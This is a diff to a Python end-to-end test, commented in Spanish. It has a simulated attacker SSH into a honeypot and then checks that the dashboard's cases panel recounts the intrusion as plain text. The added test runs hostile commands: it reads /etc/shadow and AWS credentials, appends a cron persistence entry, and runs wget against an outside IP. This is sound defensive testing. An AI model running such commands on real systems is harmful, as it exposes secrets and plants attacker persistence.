@@ -395,6 +395,22 @@ def main():
         if a.shots:
             c.shot(os.path.join(a.shots, "4-telemetria.png"))
 
+        # ── casos: un atacante entra por SSH de verdad, lee un señuelo y deja persistencia; el panel lo cuenta en palabras ──
+        hs = HoneySession(ssh_port)
+        if check("un atacante entra por SSH al señuelo", hs.open()):
+            hs.run("cat /etc/shadow"); hs.run("cat /root/.aws/credentials"); hs.run("echo '* * * * * /tmp/x' >> /etc/crontabs/root"); hs.run("wget -T 2 -q http://203.0.113.9/x")
+            time.sleep(1); hs.close()
+        row = "[...document.querySelectorAll('#case-rows tr')].find(tr => /SSH/.test(tr.textContent) && +tr.children[5].textContent > 0)"
+        check("«Casos» tiene su renglon, con los señuelos que leyo", wait_for(lambda: c.js("!!" + row), 60))
+        c.js(row + ".querySelector('button').click()")
+        told = lambda: c.js("[...document.querySelectorAll('#case-story li')].map(li => li.textContent).join('\\n')") or ""
+        check("y al abrirlo cuenta que leyo /etc/shadow", wait_for(lambda: "/etc/shadow" in told(), 20), told()[:400])
+        check("y que quiso salir a 203.0.113.9", wait_for(lambda: "203.0.113.9" in told(), 20), told()[:400])
+        check("la historia es texto: ningun renglon tiene HTML adentro de sus celdas", c.js("[...document.querySelectorAll('#case-story li span')].every(x => x.children.length === 0)"))
+        if a.shots:
+            c.js("document.getElementById('case-panel').scrollIntoView()"); time.sleep(0.5)
+            c.shot(os.path.join(a.shots, "4b-casos.png"))
+
         # ── la pagina no rompio nada ──
         c.drain()
         errs = []
